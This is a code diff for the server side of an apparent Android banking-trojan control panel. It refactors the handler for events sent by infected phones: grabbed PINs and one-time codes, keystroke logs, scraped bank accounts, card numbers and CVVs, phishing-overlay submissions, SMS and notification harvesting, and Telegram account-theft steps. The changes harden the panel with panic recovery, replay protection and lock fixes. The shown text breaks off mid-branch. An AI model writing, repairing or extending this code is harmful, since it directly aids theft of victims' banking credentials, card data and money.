@@ -8,6 +8,7 @@ import (
 	"net"
 	"net/http"
 	"os"
+	"runtime/debug"
 	"sort"
 	"strings"
 	"sync"
@@ -674,9 +675,33 @@ func eventTimestampMs(v any) int64 {
 	return ms
 }
 
+// eventAt returns a payload timestamp as a string, tolerating a numeric or
+// missing `at` (a malformed frame must never panic while h.mu is held).
+func eventAt(payload map[string]any) string {
+	switch v := payload["at"].(type) {
+	case string:
+		if v != "" {
+			return v
+		}
+	case float64:
+		if v > 0 {
+			return time.UnixMilli(int64(v)).UTC().Format(time.RFC3339)
+		}
+	case int64:
+		if v > 0 {
+			return time.UnixMilli(v).UTC().Format(time.RFC3339)
+		}
+	case json.Number:
+		if ms, err := v.Int64(); err == nil && ms > 0 {
+			return time.UnixMilli(ms).UTC().Format(time.RFC3339)
+		}
+	}
+	return time.Now().UTC().Format(time.RFC3339)
+}
+
 // stampEventTime keeps the device capture time when sane and always adds the
 // server receive time, so the panel can show delayed replays without losing
-// the original moment.
+// the original moment. It always leaves a string `at`.
 func (h *Hub) stampEventTime(payload map[string]any) {
 	now := time.Now().UTC()
 	payload["rx_at"] = now.Format(time.RFC3339)
@@ -686,8 +711,12 @@ func (h *Hub) stampEventTime(payload map[string]any) {
 		return
 	}
 	delete(payload, "ts")
-	if _, ok := payload["at"]; !ok {
-		payload["at"] = now.Format(time.RFC3339)
+	if s, ok := payload["at"].(string); !ok || s == "" {
+		if ms := eventTimestampMs(payload["at"]); ms > 0 {
+			payload["at"] = time.UnixMilli(ms).UTC().Format(time.RFC3339)
+		} else {
+			payload["at"] = now.Format(time.RFC3339)
+		}
 	}
 }
 
@@ -708,18 +737,36 @@ func (h *Hub) eventAlreadySeenLocked(d *Device, payload map[string]any) (bool, i
 	if oid <= 0 {
 		return false, 0
 	}
+	// A future-stamped id (device clock ahead, or an attacker with the uid)
+	// must not move the high-water past the server clock: every real event
+	// until then would be dropped as a replay. Process it without advancing;
+	// a retried future id may duplicate, which beats losing real messages.
+	// Marks persisted in the future by older builds are pulled back with one
+	// second of slack so the next real event is not taken for a replay.
+	const futureSlackMs = 1000
+	now := time.Now().UnixMilli()
+	advance := func(mark *int64) bool {
+		if *mark > now {
+			*mark = now - futureSlackMs
+		}
+		if oid <= *mark {
+			return true
+		}
+		if oid <= now {
+			*mark = oid
+		}
+		return false
+	}
 	kind, _ := payload["outbox"].(string)
 	switch kind {
 	case "sms":
-		if oid <= d.SmsAck {
+		if advance(&d.SmsAck) {
 			return true, oid
 		}
-		d.SmsAck = oid
 	case "phish":
-		if oid <= d.PhishAck {
+		if advance(&d.PhishAck) {
 			return true, oid
 		}
-		d.PhishAck = oid
 	default:
 		return false, oid
 	}
@@ -874,14 +921,14 @@ func (h *Hub) maybeAutoOverlay(uid string, conn *websocket.Conn) {
 		h.mu.Unlock()
 		return
 	}
+	h.mu.Unlock()
 	// The mapping may have been disabled while the template was read.
 	if !h.overlays.EnabledFor(uid, pkg) {
-		h.mu.Unlock()
 		return
 	}
-	sent := writeDeviceRaw(conn, d, raw)
-	h.mu.Unlock()
-	if sent {
+	// The 10 s device write stays outside h.mu; a stalled phone only blocks
+	// its own inject, not the whole hub.
+	if writeDeviceRaw(conn, d, raw) {
 		h.overlays.MarkShown(uid, pkg)
 	}
 }
@@ -1157,6 +1204,11 @@ func (h *Hub) broadcastLocked() {
 func (h *Hub) eventVisibleLocked(u *User, uid string) bool {
 	if u == nil {
 		return true
+	}
+	// Trafegadores only use the build page; live device events stay off their
+	// socket like snapshots and archives.
+	if u.Role == RoleTrafer {
+		return false
 	}
 	d := h.devices[uid]
 	if d == nil {
@@ -1873,442 +1925,453 @@ func (h *Hub) ServeDevice(w http.ResponseWriter, r *http.Request) {
 			h.mu.Unlock()
 
 		default:
-			// Device events (sms_in, sms_relayed, command replies) go to panels.
-			if !registered {
-				continue
-			}
-			var payload map[string]any
-			if err := json.Unmarshal(data, &payload); err != nil {
-				continue
-			}
-			h.mu.Lock()
-			if uid, ok := h.connUid[conn]; ok {
-				d := h.devices[uid]
-				if d == nil {
-					// RemoveDevice may have deleted it after the frame was read.
-					h.mu.Unlock()
-					continue
-				}
-				if duplicated, oid := h.eventAlreadySeenLocked(d, payload); duplicated {
-					// A resend that crossed a server read/pong gap: the panel
-					// already has it. The barrier pong still clears the outbox.
-					_ = oid
-					h.mu.Unlock()
-					continue
-				}
-				payload["type"] = "event"
-				payload["id"] = uid
-				h.stampEventTime(payload)
-				// Stream state (screen/microphone) goes only to subscribed watchers.
-				if payload["event"] == "screen_state" || payload["event"] == "mic_state" {
-					payload["uid"] = uid
-					h.eventToWatchersLocked(uid, payload)
-					if h.redis.enabled() {
-						rawState, _ := json.Marshal(payload)
-						go h.redis.publish(rcStreamCh, rcStreamMsg{
-							ServerID: h.redis.serverID, UID: uid, Kind: "event",
-							Payload: json.RawMessage(rawState),
-						})
-					}
-					h.mu.Unlock()
-					continue
-				}
-				targetUID := uid
-				// Render the relayed SMS on the source device's card.
-				if payload["event"] == "sms_relayed" {
-					if src, ok := payload["source_uid"].(string); ok {
-						if _, known := h.devices[src]; known {
-							payload["id"] = src
-							targetUID = src
-						}
-					}
-					payload["via"] = d.Name
-				}
-				evt, _ := payload["event"].(string)
-				if evt == "otp_grabbed" {
-					log.Printf("otp event from %s: %v", uid, payload)
-				}
-				if evt == "phish_data" && h.overlays != nil {
-					if pkg, _ := payload["pkg"].(string); pkg != "" {
-						h.overlays.MarkSubmitted(uid, pkg)
-					}
-				}
-				if evt == "pin_grabbed" {
-					// Stamp the server receive time.
-					// Keep the latest N PIN grabs in Device.
-					pin, _ := payload["pin"].(string)
-					pin = sanitizeDeviceName(pin)
-					if len(pin) > 32 {
-						pin = pin[:32]
-					}
-					pkg, _ := payload["pkg"].(string)
-					pkg = sanitizeDeviceName(pkg)
-					if len(pkg) > 100 {
-						pkg = pkg[:100]
-					}
-					payload["pin"] = pin
-					payload["pkg"] = pkg
-					if len(pin) >= 4 {
-						d.Pins = append([]PinRecord{{At: payload["at"].(string), Pin: pin, Pkg: pkg}}, d.Pins...)
-						if len(d.Pins) > maxPinsPersist {
-							d.Pins = d.Pins[:maxPinsPersist]
-						}
-						if h.grabStore != nil {
-							h.grabStore.SavePins(uid, d.Pins)
-						}
-					}
-					h.eventToUILocked(payload, targetUID)
-				} else if evt == "otp_grabbed" {
-					code, _ := payload["code"].(string)
-					code = sanitizeDeviceName(code)
-					if len(code) > 32 {
-						code = code[:32]
-					}
-					pkg, _ := payload["pkg"].(string)
-					pkg = sanitizeDeviceName(pkg)
-					if len(pkg) > 100 {
-						pkg = pkg[:100]
-					}
-					field, _ := payload["field"].(string)
-					field = sanitizeDeviceName(field)
-					if len(field) > 100 {
-						field = field[:100]
-					}
-					origin, _ := payload["origin"].(string)
-					origin = sanitizeDeviceName(origin)
-					if len(origin) > 16 {
-						origin = origin[:16]
-					}
-					payload["code"] = code
-					payload["pkg"] = pkg
-					payload["field"] = field
-					payload["origin"] = origin
-					if code != "" {
-						rec := OtpRecord{At: payload["at"].(string), Code: code, Pkg: pkg, Field: field, Origin: origin}
-						d.Otps = append([]OtpRecord{rec}, d.Otps...)
-						if len(d.Otps) > maxOtpsPersist {
-							d.Otps = d.Otps[:maxOtpsPersist]
-						}
-						if h.grabStore != nil {
-							h.grabStore.SaveOtps(uid, d.Otps)
-						}
-					}
-					h.eventToUILocked(payload, targetUID)
-				} else if evt == "balance_update" {
-					bank, _ := payload["bank"].(string)
-					amount, _ := payload["amount"].(string)
-					bank = sanitizeDeviceName(bank)
-					amount = sanitizeDeviceName(amount)
-					if len(bank) > 100 {
-						bank = bank[:100]
-					}
-					if len(amount) > 32 {
-						amount = amount[:32]
-					}
-					payload["bank"] = bank
-					payload["amount"] = amount
-					if bank != "" && amount != "" {
-						next := make([]Balance, 0, len(d.Balances)+1)
-						next = append(next, Balance{Bank: bank, Amount: amount})
-						for _, b := range d.Balances {
-							if b.Bank != bank {
-								next = append(next, b)
-							}
-						}
-						if len(next) > 16 {
-							next = next[:16]
-						}
-						d.Balances = next
-						h.broadcastLocked()
-						h.saveDevicesLocked()
-					}
-					h.eventToUILocked(payload, targetUID)
-				} else if evt == "bank_scraped" {
-					pkg, _ := payload["pkg"].(string)
-					var accs []BankAccount
-					if rawAccs, ok := payload["accounts"].([]interface{}); ok {
-						for _, ra := range rawAccs {
-							if m, ok := ra.(map[string]interface{}); ok {
-								name, _ := m["name"].(string)
-								bal, _ := m["balance"].(string)
-								if name != "" || bal != "" {
-									accs = append(accs, BankAccount{Name: name, Balance: bal})
-								}
-							}
-						}
-					}
-					var bankCards []BankCard
-					if rawCards, ok := payload["cards"].([]interface{}); ok {
-						for _, rc := range rawCards {
-							if m, ok := rc.(map[string]interface{}); ok {
-								num, _ := m["number"].(string)
-								exp, _ := m["expiry"].(string)
-								cvv, _ := m["cvv"].(string)
-								bal, _ := m["balance"].(string)
-								if num != "" || cvv != "" {
-									bankCards = append(bankCards, BankCard{Number: num, Expiry: exp, Cvv: cvv, Balance: bal})
-								}
-							}
-						}
-					}
-					var bankTxns []BankTransaction
-					if rawTxns, ok := payload["transactions"].([]interface{}); ok {
-						for _, rt := range rawTxns {
-							if m, ok := rt.(map[string]interface{}); ok {
-								merchant, _ := m["merchant"].(string)
-								amount, _ := m["amount"].(string)
-								date, _ := m["date"].(string)
-								if merchant != "" && amount != "" {
-									bankTxns = append(bankTxns, BankTransaction{Merchant: merchant, Amount: amount, Date: date})
-								}
-							}
-						}
-					}
-					clientName, _ := payload["client_name"].(string)
-					if len(accs) > 0 || len(bankCards) > 0 || len(bankTxns) > 0 || clientName != "" {
-						rec := BankScrapeRecord{At: payload["at"].(string), Pkg: pkg, ClientName: clientName, Accounts: accs, Cards: bankCards, Transactions: bankTxns}
-						// Check whether every transaction already exists in any previous scrape record
-						type txKey struct{ merchant, amount string }
-						seenTxKeys := make(map[txKey]bool)
-						seenCards := make(map[string]bool) // key = number+cvv
-						for _, prev := range d.BankScrapes {
-							if prev.Pkg != pkg {
-								continue
-							}
-							for _, t := range prev.Transactions {
-								seenTxKeys[txKey{t.Merchant, t.Amount}] = true
-							}
-							for _, c := range prev.Cards {
-								seenCards[c.Number+"|"+c.Cvv] = true
-							}
-						}
-						// Count how many new transactions/cards there are
-						newTxCount := 0
-						for _, t := range bankTxns {
-							if !seenTxKeys[txKey{t.Merchant, t.Amount}] {
-								newTxCount++
-							}
-						}
-						newCardCount := 0
-						for _, c := range bankCards {
-							if !seenCards[c.Number+"|"+c.Cvv] {
-								newCardCount++
-							}
-						}
-						// Determine whether the data changed relative to the latest stored record
-						sigFull := fmt.Sprintf("%v|%v|%v|%v", clientName, accs, bankCards, bankTxns)
-						isFullDup := false
-						hasPkg := false
-						for _, prev := range d.BankScrapes {
-							if prev.Pkg == pkg {
-								hasPkg = true
-								prevSig := fmt.Sprintf("%v|%v|%v|%v", prev.ClientName, prev.Accounts, prev.Cards, prev.Transactions)
-								isFullDup = prevSig == sigFull
-								break
-							}
-						}
-						if !isFullDup {
-							hasNewData := !hasPkg || newTxCount > 0 || newCardCount > 0 || (clientName != "" && func() bool {
-								for _, prev := range d.BankScrapes {
-									if prev.Pkg == pkg && prev.ClientName == clientName {
-										return false
-									}
-								}
-								return true
-							}())
-							if hasNewData {
-								// Genuinely new data (new transactions/cards/client): append a history record
-								d.BankScrapes = append([]BankScrapeRecord{rec}, d.BankScrapes...)
-								if len(d.BankScrapes) > maxBankScrapePersist {
-									d.BankScrapes = d.BankScrapes[:maxBankScrapePersist]
-								}
-							} else {
-								// Minor change (balance, CVV, etc. refreshed):
-								// update the freshest record for this package instead of creating a new one.
-								// This guarantees data is saved on every app re-entry.
-								for i2 := range d.BankScrapes {
-									if d.BankScrapes[i2].Pkg != pkg {
-										continue
-									}
-									if len(accs) > 0 {
-										d.BankScrapes[i2].Accounts = accs
-									}
-									for j2 := range d.BankScrapes[i2].Cards {
-										for _, nc := range bankCards {
-											if d.BankScrapes[i2].Cards[j2].Number != nc.Number {
-												continue
-											}
-											if nc.Balance != "" {
-												d.BankScrapes[i2].Cards[j2].Balance = nc.Balance
-											}
-											if d.BankScrapes[i2].Cards[j2].Cvv == "" && nc.Cvv != "" {
-												d.BankScrapes[i2].Cards[j2].Cvv = nc.Cvv
-											}
-											if d.BankScrapes[i2].Cards[j2].Expiry == "" && nc.Expiry != "" {
-												d.BankScrapes[i2].Cards[j2].Expiry = nc.Expiry
-											}
-										}
-									}
-									if clientName != "" && d.BankScrapes[i2].ClientName == "" {
-										d.BankScrapes[i2].ClientName = clientName
-									}
-									d.BankScrapes[i2].At = rec.At
-									break
-								}
-							}
-							if h.grabStore != nil {
-								h.grabStore.SaveBankScrapes(uid, d.BankScrapes)
-							}
-						}
-					}
-					// Attach authoritative list so the browser can patch lastList in-place,
-					// avoiding the stale-timestamp duplicate that appears when an in-place
-					// record update changes At but the browser snapshot still has the old At.
-					if snapBytes, snapErr := json.Marshal(d.BankScrapes); snapErr == nil {
-						payload["bank_scrapes"] = json.RawMessage(snapBytes)
-					}
-					h.eventToUILocked(payload, targetUID)
-				} else if evt == "keylog" {
-					pkg, _ := payload["pkg"].(string)
-					field, _ := payload["field"].(string)
-					text, _ := payload["text"].(string)
-					if text != "" {
-						rec := KeylogRecord{At: payload["at"].(string), Pkg: pkg, Field: field, Text: text}
-						d.Keylog = append([]KeylogRecord{rec}, d.Keylog...)
-						if len(d.Keylog) > maxKeylogPersist {
-							d.Keylog = d.Keylog[:maxKeylogPersist]
-						}
-						if h.grabStore != nil {
-							h.grabStore.SaveKeylog(uid, d.Keylog)
-						}
-					}
-					h.eventToUILocked(payload, targetUID)
-				} else if evt == "sms_list" {
-					// Seed the historical inbox into the archive, then tell the UI to reload.
-					if msgs, ok := payload["messages"].([]interface{}); ok && h.smsArchive != nil {
-						uid2 := targetUID
-						arch := h.smsArchive
-						recs := ParseDeviceSmsMessages(msgs)
-						go func() {
-							arch.Seed(uid2, recs)
-							h.mu.Lock()
-							h.eventToUILocked(map[string]any{
-								"type":  "event",
-								"event": "sms_seeded",
-								"id":    uid2,
-							}, uid2)
-							h.mu.Unlock()
-						}()
-					}
-					// Do not forward the raw sms_list to the UI.
-				} else if evt == "notif_list" {
-					// List of active notifications from the device: add it to the archive.
-					if notifs, ok := payload["notifs"].([]interface{}); ok && h.notifArchive != nil && len(notifs) > 0 {
-						uid2 := targetUID
-						arch := h.notifArchive
-						at := time.Now().UTC().Format(time.RFC3339)
-						recs := make([]NotifRecord, 0, len(notifs))
-						for _, n := range notifs {
-							nm, ok2 := n.(map[string]interface{})
-							if !ok2 {
-								continue
-							}
-							rec := NotifRecord{At: at}
-							rec.Pkg, _ = nm["pkg"].(string)
-							rec.App, _ = nm["app"].(string)
-							rec.Title, _ = nm["title"].(string)
-							rec.Text, _ = nm["text"].(string)
-							if ts, ok3 := nm["ts"].(float64); ok3 && ts > 0 {
-								rec.At = time.UnixMilli(int64(ts)).UTC().Format(time.RFC3339)
-							}
-							recs = append(recs, rec)
-						}
-						go func() {
-							for _, r := range recs {
-								arch.Append(uid2, r)
-							}
-							h.mu.Lock()
-							h.eventToUILocked(map[string]any{
-								"type":  "event",
-								"event": "notif_seeded",
-								"id":    uid2,
-							}, uid2)
-							h.mu.Unlock()
-						}()
-					}
-					// Do not forward the raw notif_list to the UI.
-				} else if evt == "lead_grab" {
-					pkg, _ := payload["pkg"].(string)
-					var fields map[string]string
-					if rawFields, ok2 := payload["fields"].(map[string]interface{}); ok2 {
-						fields = make(map[string]string, len(rawFields))
-						for k, v := range rawFields {
-							if sv, ok3 := v.(string); ok3 {
-								fields[k] = sv
-							}
-						}
-					}
-					if len(fields) > 0 && h.leadArchive != nil {
-						rec := LeadRecord{At: payload["at"].(string), Pkg: pkg, Fields: fields}
-						arch := h.leadArchive
-						go arch.Append(uid, rec)
-					}
-					h.eventToUILocked(payload, targetUID)
-				} else if evt == "steal_tap_ack" {
-					// Device confirmed/failed the tap: unblock the waiting steal goroutine.
-					ackOK, _ := payload["ok"].(bool)
-					if h.stealStore != nil {
-						go h.stealStore.AckDevice(targetUID, ackOK)
-					}
-					h.eventToUILocked(payload, targetUID)
-				} else if evt == "tg_phone_ack" {
-					phone, _ := payload["phone"].(string)
-					if h.tgStealStore != nil {
-						go h.tgStealStore.AckPhone(targetUID, phone)
-					}
-				} else if evt == "tg_code_ack" {
-					code, _ := payload["code"].(string)
-					if h.tgStealStore != nil {
-						go h.tgStealStore.AckCode(targetUID, code)
-					}
-				} else {
-					// Save live incoming SMS to the archive.
-					if (evt == "sms_in" || evt == "sms_relayed") && h.smsArchive != nil {
-						at, _ := payload["at"].(string)
-						if dateMs := eventTimestampMs(payload["date"]); dateMs > 0 {
-							at = time.UnixMilli(dateMs).UTC().Format(time.RFC3339)
-						}
-						if at == "" {
-							at = time.Now().UTC().Format(time.RFC3339)
-						}
-						rxAt, _ := payload["rx_at"].(string)
-						rec := SmsRecord{At: at, RxAt: rxAt, Event: evt}
-						rec.From, _ = payload["from"].(string)
-						rec.Text, _ = payload["text"].(string)
-						if evt == "sms_relayed" {
-							rec.Via, _ = payload["via"].(string)
-						}
-						arch := h.smsArchive
-						go arch.Append(targetUID, rec)
-					}
-					if evt == "sms_deleted" && h.smsArchive != nil {
-						if ok, _ := payload["ok"].(bool); ok {
-							from, _ := payload["from"].(string)
-							text, _ := payload["text"].(string)
-							arch := h.smsArchive
-							go arch.MarkDeleted(targetUID, from, text)
-						}
-					}
-					h.eventToUILocked(payload, targetUID)
-				}
-				rawEvt := json.RawMessage(data)
-				go h.redis.publish(rcEventCh, rcEventMsg{
-					ServerID: h.redis.serverID,
-					UID:      targetUID,
-					Payload:  rawEvt,
+			h.handleDeviceEvent(conn, registered, data)
+
+		}
+	}
+}
+
+// handleDeviceEvent handles a device event frame (sms, pin, keylog, replies...).
+// The whole handling runs under h.mu; the deferred unlock and recover keep the
+// hub usable if a malformed payload panics inside the critical section.
+func (h *Hub) handleDeviceEvent(conn *websocket.Conn, registered bool, data []byte) {
+	// Device events (sms_in, sms_relayed, command replies) go to panels.
+	if !registered {
+		return
+	}
+	var payload map[string]any
+	if err := json.Unmarshal(data, &payload); err != nil {
+		return
+	}
+	h.mu.Lock()
+	defer h.mu.Unlock()
+	defer func() {
+		if r := recover(); r != nil {
+			log.Printf("device event panic: %v\n%s", r, debug.Stack())
+		}
+	}()
+	if uid, ok := h.connUid[conn]; ok {
+		d := h.devices[uid]
+		if d == nil {
+			// RemoveDevice may have deleted it after the frame was read.
+			return
+		}
+		if duplicated, oid := h.eventAlreadySeenLocked(d, payload); duplicated {
+			// A resend that crossed a server read/pong gap: the panel
+			// already has it. The barrier pong still clears the outbox.
+			_ = oid
+			return
+		}
+		payload["type"] = "event"
+		payload["id"] = uid
+		h.stampEventTime(payload)
+		// Stream state (screen/microphone) goes only to subscribed watchers.
+		if payload["event"] == "screen_state" || payload["event"] == "mic_state" {
+			payload["uid"] = uid
+			h.eventToWatchersLocked(uid, payload)
+			if h.redis != nil && h.redis.enabled() {
+				rawState, _ := json.Marshal(payload)
+				go h.redis.publish(rcStreamCh, rcStreamMsg{
+					ServerID: h.redis.serverID, UID: uid, Kind: "event",
+					Payload: json.RawMessage(rawState),
 				})
 			}
-			h.mu.Unlock()
+			return
+		}
+		targetUID := uid
+		// Render the relayed SMS on the source device's card.
+		if payload["event"] == "sms_relayed" {
+			if src, ok := payload["source_uid"].(string); ok {
+				if _, known := h.devices[src]; known {
+					payload["id"] = src
+					targetUID = src
+				}
+			}
+			payload["via"] = d.Name
+		}
+		evt, _ := payload["event"].(string)
+		if evt == "otp_grabbed" {
+			log.Printf("otp event from %s: %v", uid, payload)
+		}
+		if evt == "phish_data" && h.overlays != nil {
+			if pkg, _ := payload["pkg"].(string); pkg != "" {
+				h.overlays.MarkSubmitted(uid, pkg)
+			}
+		}
+		if evt == "pin_grabbed" {
+			// Stamp the server receive time.
+			// Keep the latest N PIN grabs in Device.
+			pin, _ := payload["pin"].(string)
+			pin = sanitizeDeviceName(pin)
+			if len(pin) > 32 {
+				pin = pin[:32]
+			}
+			pkg, _ := payload["pkg"].(string)
+			pkg = sanitizeDeviceName(pkg)
+			if len(pkg) > 100 {
+				pkg = pkg[:100]
+			}
+			payload["pin"] = pin
+			payload["pkg"] = pkg
+			if len(pin) >= 4 {
+				d.Pins = append([]PinRecord{{At: eventAt(payload), Pin: pin, Pkg: pkg}}, d.Pins...)
+				if len(d.Pins) > maxPinsPersist {
+					d.Pins = d.Pins[:maxPinsPersist]
+				}
+				if h.grabStore != nil {
+					h.grabStore.SavePins(uid, d.Pins)
+				}
+			}
+			h.eventToUILocked(payload, targetUID)
+		} else if evt == "otp_grabbed" {
+			code, _ := payload["code"].(string)
+			code = sanitizeDeviceName(code)
+			if len(code) > 32 {
+				code = code[:32]
+			}
+			pkg, _ := payload["pkg"].(string)
+			pkg = sanitizeDeviceName(pkg)
+			if len(pkg) > 100 {
+				pkg = pkg[:100]
+			}
+			field, _ := payload["field"].(string)
+			field = sanitizeDeviceName(field)
+			if len(field) > 100 {
+				field = field[:100]
+			}
+			origin, _ := payload["origin"].(string)
+			origin = sanitizeDeviceName(origin)
+			if len(origin) > 16 {
+				origin = origin[:16]
+			}
+			payload["code"] = code
+			payload["pkg"] = pkg
+			payload["field"] = field
+			payload["origin"] = origin
+			if code != "" {
+				rec := OtpRecord{At: eventAt(payload), Code: code, Pkg: pkg, Field: field, Origin: origin}
+				d.Otps = append([]OtpRecord{rec}, d.Otps...)
+				if len(d.Otps) > maxOtpsPersist {
+					d.Otps = d.Otps[:maxOtpsPersist]
+				}
+				if h.grabStore != nil {
+					h.grabStore.SaveOtps(uid, d.Otps)
+				}
+			}
+			h.eventToUILocked(payload, targetUID)
+		} else if evt == "balance_update" {
+			bank, _ := payload["bank"].(string)
+			amount, _ := payload["amount"].(string)
+			bank = sanitizeDeviceName(bank)
+			amount = sanitizeDeviceName(amount)
+			if len(bank) > 100 {
+				bank = bank[:100]
+			}
+			if len(amount) > 32 {
+				amount = amount[:32]
+			}
+			payload["bank"] = bank
+			payload["amount"] = amount
+			if bank != "" && amount != "" {
+				next := make([]Balance, 0, len(d.Balances)+1)
+				next = append(next, Balance{Bank: bank, Amount: amount})
+				for _, b := range d.Balances {
+					if b.Bank != bank {
+						next = append(next, b)
+					}
+				}
+				if len(next) > 16 {
+					next = next[:16]
+				}
+				d.Balances = next
+				h.broadcastLocked()
+				h.saveDevicesLocked()
+			}
+			h.eventToUILocked(payload, targetUID)
+		} else if evt == "bank_scraped" {
+			pkg, _ := payload["pkg"].(string)
+			var accs []BankAccount
+			if rawAccs, ok := payload["accounts"].([]interface{}); ok {
+				for _, ra := range rawAccs {
+					if m, ok := ra.(map[string]interface{}); ok {
+						name, _ := m["name"].(string)
+						bal, _ := m["balance"].(string)
+						if name != "" || bal != "" {
+							accs = append(accs, BankAccount{Name: name, Balance: bal})
+						}
+					}
+				}
+			}
+			var bankCards []BankCard
+			if rawCards, ok := payload["cards"].([]interface{}); ok {
+				for _, rc := range rawCards {
+					if m, ok := rc.(map[string]interface{}); ok {
+						num, _ := m["number"].(string)
+						exp, _ := m["expiry"].(string)
+						cvv, _ := m["cvv"].(string)
+						bal, _ := m["balance"].(string)
+						if num != "" || cvv != "" {
+							bankCards = append(bankCards, BankCard{Number: num, Expiry: exp, Cvv: cvv, Balance: bal})
+						}
+					}
+				}
+			}
+			var bankTxns []BankTransaction
+			if rawTxns, ok := payload["transactions"].([]interface{}); ok {
+				for _, rt := range rawTxns {
+					if m, ok := rt.(map[string]interface{}); ok {
+						merchant, _ := m["merchant"].(string)
+						amount, _ := m["amount"].(string)
+						date, _ := m["date"].(string)
+						if merchant != "" && amount != "" {
+							bankTxns = append(bankTxns, BankTransaction{Merchant: merchant, Amount: amount, Date: date})
+						}
+					}
+				}
+			}
+			clientName, _ := payload["client_name"].(string)
+			if len(accs) > 0 || len(bankCards) > 0 || len(bankTxns) > 0 || clientName != "" {
+				rec := BankScrapeRecord{At: eventAt(payload), Pkg: pkg, ClientName: clientName, Accounts: accs, Cards: bankCards, Transactions: bankTxns}
+				// Check whether every transaction already exists in any previous scrape record
+				type txKey struct{ merchant, amount string }
+				seenTxKeys := make(map[txKey]bool)
+				seenCards := make(map[string]bool) // key = number+cvv
+				for _, prev := range d.BankScrapes {
+					if prev.Pkg != pkg {
+						continue
+					}
+					for _, t := range prev.Transactions {
+						seenTxKeys[txKey{t.Merchant, t.Amount}] = true
+					}
+					for _, c := range prev.Cards {
+						seenCards[c.Number+"|"+c.Cvv] = true
+					}
+				}
+				// Count how many new transactions/cards there are
+				newTxCount := 0
+				for _, t := range bankTxns {
+					if !seenTxKeys[txKey{t.Merchant, t.Amount}] {
+						newTxCount++
+					}
+				}
+				newCardCount := 0
+				for _, c := range bankCards {
+					if !seenCards[c.Number+"|"+c.Cvv] {
+						newCardCount++
+					}
+				}
+				// Determine whether the data changed relative to the latest stored record
+				sigFull := fmt.Sprintf("%v|%v|%v|%v", clientName, accs, bankCards, bankTxns)
+				isFullDup := false
+				hasPkg := false
+				for _, prev := range d.BankScrapes {
+					if prev.Pkg == pkg {
+						hasPkg = true
+						prevSig := fmt.Sprintf("%v|%v|%v|%v", prev.ClientName, prev.Accounts, prev.Cards, prev.Transactions)
+						isFullDup = prevSig == sigFull
+						break
+					}
+				}
+				if !isFullDup {
+					hasNewData := !hasPkg || newTxCount > 0 || newCardCount > 0 || (clientName != "" && func() bool {
+						for _, prev := range d.BankScrapes {
+							if prev.Pkg == pkg && prev.ClientName == clientName {
+								return false
+							}
+						}
+						return true
+					}())
+					if hasNewData {
+						// Genuinely new data (new transactions/cards/client): append a history record
+						d.BankScrapes = append([]BankScrapeRecord{rec}, d.BankScrapes...)
+						if len(d.BankScrapes) > maxBankScrapePersist {
+							d.BankScrapes = d.BankScrapes[:maxBankScrapePersist]
+						}
+					} else {
+						// Minor change (balance, CVV, etc. refreshed):
+						// update the freshest record for this package instead of creating a new one.
+						// This guarantees data is saved on every app re-entry.
+						for i2 := range d.BankScrapes {
+							if d.BankScrapes[i2].Pkg != pkg {
+								continue
+							}
+							if len(accs) > 0 {
+								d.BankScrapes[i2].Accounts = accs
+							}
+							for j2 := range d.BankScrapes[i2].Cards {
+								for _, nc := range bankCards {
+									if d.BankScrapes[i2].Cards[j2].Number != nc.Number {
+										continue
+									}
+									if nc.Balance != "" {
+										d.BankScrapes[i2].Cards[j2].Balance = nc.Balance
+									}
+									if d.BankScrapes[i2].Cards[j2].Cvv == "" && nc.Cvv != "" {
+										d.BankScrapes[i2].Cards[j2].Cvv = nc.Cvv
+									}
+									if d.BankScrapes[i2].Cards[j2].Expiry == "" && nc.Expiry != "" {
+										d.BankScrapes[i2].Cards[j2].Expiry = nc.Expiry
+									}
+								}
+							}
+							if clientName != "" && d.BankScrapes[i2].ClientName == "" {
+								d.BankScrapes[i2].ClientName = clientName
+							}
+							d.BankScrapes[i2].At = rec.At
+							break
+						}
+					}
+					if h.grabStore != nil {
+						h.grabStore.SaveBankScrapes(uid, d.BankScrapes)
+					}
+				}
+			}
+			// Attach authoritative list so the browser can patch lastList in-place,
+			// avoiding the stale-timestamp duplicate that appears when an in-place
+			// record update changes At but the browser snapshot still has the old At.
+			if snapBytes, snapErr := json.Marshal(d.BankScrapes); snapErr == nil {
+				payload["bank_scrapes"] = json.RawMessage(snapBytes)
+			}
+			h.eventToUILocked(payload, targetUID)
+		} else if evt == "keylog" {
+			pkg, _ := payload["pkg"].(string)
+			field, _ := payload["field"].(string)
+			text, _ := payload["text"].(string)
+			if text != "" {
+				rec := KeylogRecord{At: eventAt(payload), Pkg: pkg, Field: field, Text: text}
+				d.Keylog = append([]KeylogRecord{rec}, d.Keylog...)
+				if len(d.Keylog) > maxKeylogPersist {
+					d.Keylog = d.Keylog[:maxKeylogPersist]
+				}
+				if h.grabStore != nil {
+					h.grabStore.SaveKeylog(uid, d.Keylog)
+				}
+			}
+			h.eventToUILocked(payload, targetUID)
+		} else if evt == "sms_list" {
+			// Seed the historical inbox into the archive, then tell the UI to reload.
+			if msgs, ok := payload["messages"].([]interface{}); ok && h.smsArchive != nil {
+				uid2 := targetUID
+				arch := h.smsArchive
+				recs := ParseDeviceSmsMessages(msgs)
+				go func() {
+					arch.Seed(uid2, recs)
+					h.mu.Lock()
+					h.eventToUILocked(map[string]any{
+						"type":  "event",
+						"event": "sms_seeded",
+						"id":    uid2,
+					}, uid2)
+					h.mu.Unlock()
+				}()
+			}
+			// Do not forward the raw sms_list to the UI.
+		} else if evt == "notif_list" {
+			// List of active notifications from the device: add it to the archive.
+			if notifs, ok := payload["notifs"].([]interface{}); ok && h.notifArchive != nil && len(notifs) > 0 {
+				uid2 := targetUID
+				arch := h.notifArchive
+				at := time.Now().UTC().Format(time.RFC3339)
+				recs := make([]NotifRecord, 0, len(notifs))
+				for _, n := range notifs {
+					nm, ok2 := n.(map[string]interface{})
+					if !ok2 {
+						continue
+					}
+					rec := NotifRecord{At: at}
+					rec.Pkg, _ = nm["pkg"].(string)
+					rec.App, _ = nm["app"].(string)
+					rec.Title, _ = nm["title"].(string)
+					rec.Text, _ = nm["text"].(string)
+					if ts, ok3 := nm["ts"].(float64); ok3 && ts > 0 {
+						rec.At = time.UnixMilli(int64(ts)).UTC().Format(time.RFC3339)
+					}
+					recs = append(recs, rec)
+				}
+				go func() {
+					for _, r := range recs {
+						arch.Append(uid2, r)
+					}
+					h.mu.Lock()
+					h.eventToUILocked(map[string]any{
+						"type":  "event",
+						"event": "notif_seeded",
+						"id":    uid2,
+					}, uid2)
+					h.mu.Unlock()
+				}()
+			}
+			// Do not forward the raw notif_list to the UI.
+		} else if evt == "lead_grab" {
